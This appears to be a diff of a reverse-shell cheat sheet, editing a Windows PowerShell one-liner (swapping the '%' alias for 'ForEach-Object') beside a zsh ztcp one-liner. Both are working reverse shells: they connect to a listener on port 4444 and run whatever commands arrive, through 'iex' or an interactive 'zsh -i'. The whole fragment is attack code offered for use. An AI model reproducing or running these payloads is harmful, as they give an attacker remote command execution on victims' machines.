@@ -55,7 +55,7 @@ zsh -c 'zmodload zsh/net/tcp && ztcp 127.0.0.1 4444 && zsh -i <&$REPLY >&$REPLY 
 **windows**
 
 ```bash
-powershell -nop -c "$c=New-Object System.Net.Sockets.TCPClient('127.0.0.1',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$w=([Text.Encoding]::ASCII).GetBytes($r);$s.Write($w,0,$w.Length)}"
+powershell -nop -c "$c=New-Object System.Net.Sockets.TCPClient('127.0.0.1',4444);$s=$c.GetStream();[byte[]]$b=0..65535|ForEach-Object{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$w=([Text.Encoding]::ASCII).GetBytes($r);$s.Write($w,0,$w.Length)}"
 ```
 
 </details>
